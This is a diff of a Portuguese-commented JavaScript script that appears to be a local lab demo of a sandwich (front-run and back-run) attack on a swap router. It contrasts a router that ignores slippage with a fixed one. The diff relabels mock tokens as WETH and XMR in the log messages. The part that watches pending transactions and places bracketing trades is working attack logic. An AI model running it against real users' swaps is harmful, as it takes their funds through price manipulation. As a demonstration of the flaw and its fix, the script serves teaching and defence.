@@ -82,10 +82,10 @@ const tx = (who, address, abi, functionName, args, extra = {}) => who.wallet.wri
 
 if ((await pub.getCode({ address: routerVuln }) ?? '0x') === '0x') throw new Error('contratos nao encontrados na chain (deploy antigo?).');
 const eveCap = VICTIM_AMOUNT * EVE_MULT;
-console.log(`Roteador da vitima: ${USE_FIXED ? 'CORRIGIDO (respeita slippage)' : 'VULNERAVEL (ignora slippage)'} | troca da vitima: ${fmt(VICTIM_AMOUNT)} LTA | capital do atacante: ${fmt(eveCap)} LTA`);
+console.log(`Roteador da vitima: ${USE_FIXED ? 'CORRIGIDO (respeita slippage)' : 'VULNERAVEL (ignora slippage)'} | troca da vitima: ${fmt(VICTIM_AMOUNT)} WETH | capital do atacante: ${fmt(eveCap)} WETH`);
 
 // ---------------------------------------------------------------- preparacao (saldos e aprovacoes)
-console.log('==> Preparando contas (mint de LTA e aprovacoes)...');
+console.log('==> Preparando contas (mint de WETH e aprovacoes)...');
 await Promise.all([
   (async () => {
     await done(await tx(eve, tokenA, erc20, 'mint', [eve.address, eveCap]));
@@ -114,7 +114,7 @@ async function onPending(hash) {
   const frontTip = vTip * 3n + GWEI; const backTip = vTip / 2n > 0n ? vTip / 2n : 1n;
   mine.in = amountIn * EVE_MULT < eveCap ? amountIn * EVE_MULT : eveCap;
   mine.out = await read(routerVuln, routerAbi, 'quote', [tokenA, tokenB, mine.in]); // o que o front-run vai render
-  console.log(`[searcher] viu troca pendente ${hash.slice(0, 12)}... de ${t.from.slice(0, 8)}: ${fmt(amountIn)} LTA -> envio front-run (gorjeta ${frontTip / GWEI} gwei) e back-run (${Number(backTip) / 1e9} gwei)`);
+  console.log(`[searcher] viu troca pendente ${hash.slice(0, 12)}... de ${t.from.slice(0, 8)}: ${fmt(amountIn)} WETH -> envio front-run (gorjeta ${frontTip / GWEI} gwei) e back-run (${Number(backTip) / 1e9} gwei)`);
   const nonce = await pub.getTransactionCount({ address: eve.address, blockTag: 'pending' });
   const fees = (tip) => ({ gas: 300_000n, maxPriorityFeePerGas: tip, maxFeePerGas: base * 2n + tip });
   const deadline = BigInt(Math.floor(Date.now() / 1000) + 600);
@@ -130,7 +130,7 @@ const eveA0 = await bal(tokenA, eve.address); const vicB0 = await bal(tokenB, vi
 const quoted = await read(routerFixed, routerAbi, 'quote', [tokenA, tokenB, VICTIM_AMOUNT]);
 const minOut = (quoted * 98n) / 100n;
 const base = (await pub.getBlock()).baseFeePerGas ?? GWEI; const vTip = 2n * GWEI;
-console.log(`==> Vitima troca ${fmt(VICTIM_AMOUNT)} LTA esperando ~${fmt(quoted)} LTB (minimo ${fmt(minOut)})...`);
+console.log(`==> Vitima troca ${fmt(VICTIM_AMOUNT)} WETH esperando ~${fmt(quoted)} XMR (minimo ${fmt(minOut)})...`);
 const vHash = await tx(victim, victimRouter, routerAbi, 'swapExactTokensForTokens',
   [VICTIM_AMOUNT, minOut, tokenA, tokenB, victim.address, BigInt(Math.floor(Date.now() / 1000) + 600)],
   { gas: 300_000n, maxPriorityFeePerGas: vTip, maxFeePerGas: base * 2n + vTip });
@@ -153,10 +153,10 @@ const same = fRcpt && bRcpt && fRcpt.blockNumber === vRcpt.blockNumber && bRcpt.
 console.log(`ordem     : ${same ? 'sanduiche COMPLETO no mesmo bloco (front, vitima, back)' : 'dividido/fora de ordem (as 3 txs nao cairam juntas no mesmo bloco)'}`);
 if (vRcpt.status === 'success') {
   const loss = quoted > 0n ? Number((quoted - vicGot) * 10000n / quoted) / 100 : 0;
-  console.log(`vitima recebeu ${fmt(vicGot)} LTB (cotacao era ${fmt(quoted)}): perdeu ${loss}% para o sanduiche`);
+  console.log(`vitima recebeu ${fmt(vicGot)} XMR (cotacao era ${fmt(quoted)}): perdeu ${loss}% para o sanduiche`);
 } else {
-  console.log('vitima: a troca REVERTEU (limite de slippage respeitado): nenhum LTB perdido, so o gas.');
+  console.log('vitima: a troca REVERTEU (limite de slippage respeitado): nenhum XMR perdido, so o gas.');
 }
-console.log(`atacante  : ${eveProfit >= 0n ? 'LUCRO' : 'PREJUIZO'} de ${fmt(eveProfit < 0n ? -eveProfit : eveProfit)} LTA`);
+console.log(`atacante  : ${eveProfit >= 0n ? 'LUCRO' : 'PREJUIZO'} de ${fmt(eveProfit < 0n ? -eveProfit : eveProfit)} WETH`);
 console.log('========================================================');
 process.exit(0);
